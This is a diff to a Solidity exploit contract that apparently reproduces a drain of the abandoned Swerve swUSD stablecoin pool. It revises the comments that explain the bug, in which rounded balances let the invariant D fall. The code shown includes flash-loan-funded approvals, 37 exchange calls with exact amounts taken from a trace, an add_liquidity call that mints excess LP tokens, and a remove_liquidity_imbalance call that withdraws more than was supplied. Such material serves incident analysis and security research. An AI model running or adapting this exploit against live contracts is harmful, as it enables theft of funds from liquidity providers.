@@ -6,12 +6,12 @@ pragma solidity ^0.8.19;
 // (SparkLend, Uniswap V3, Aave V2) supply the four-coin working capital, so the
 // contract starts empty and the ETH left after every loan is repaid is the profit.
 //
-// The Swerve swUSD pool is a Curve y-pool fork holding DAI/USDC/USDT/TUSD, abandoned
-// down to ~301K of total reserves. It prices every exchange / add_liquidity /
-// remove_liquidity_imbalance solely from its own instantaneous self.balances — no
-// oracle, no TWAP, no deviation bound. 37 exchanges press coin 1 (USDC) toward ~1 wei;
-// in get_D the term D_P = D_P * D / (_x * N_COINS + 1) then degenerates, distorting the
-// invariant D. add_liquidity against that degenerate D mints an outsized LP amount, and
+// The Swerve swUSD pool holds DAI/USDC/USDT/TUSD, abandoned down to ~301K of total
+// reserves, and delegatecalls Curve's sUSD swap logic. That code stores the bought
+// coin's balance rounded down to a whole token unit, and nothing checks that a swap
+// leaves the invariant D no lower. 37 exchanges press coin 1 (USDC) down to a single
+// unit; from the 24th the rounding outweighs the swap fee and D falls from 302,844 to
+// 236,033. add_liquidity against that deflated D mints an outsized LP amount, and
 // remove_liquidity_imbalance pulls the four-coin set back out for more value than went in.
 
 interface IERC20 {
@@ -179,8 +179,8 @@ contract Exploit {
         _approve(USDT, address(swerve), type(uint256).max);
         _approve(TUSD, address(swerve), type(uint256).max);
 
-        // 37 exchanges press coin 1 (USDC) toward ~1 wei (exact dx values from the trace),
-        // degenerating the pool's self-balances-only StableSwap invariant.
+        // 37 exchanges press coin 1 (USDC) down to a single unit (exact dx values from the trace);
+        // each stores USDC's balance rounded down, and from the 24th the invariant D falls.
         swerve.exchange(3, 1, 123000000000000000000000, 0);
         swerve.exchange(0, 1, 28584141643824027997514, 0);
         swerve.exchange(2, 1, 27166486865, 0);
@@ -219,7 +219,7 @@ contract Exploit {
         swerve.exchange(0, 1, 9836714585364825131203622, 0);
         swerve.exchange(2, 1, 5060517393811, 0);
 
-        // VULN: mint an outsized LP amount against the degenerate invariant D
+        // VULN: mint an outsized LP amount against the deflated invariant D
         swerve.add_liquidity([uint256(0), 7_000_000e6, 0, 0], 0);
         // withdraw the imbalanced four-coin set — more value than was supplied
         swerve.remove_liquidity_imbalance(
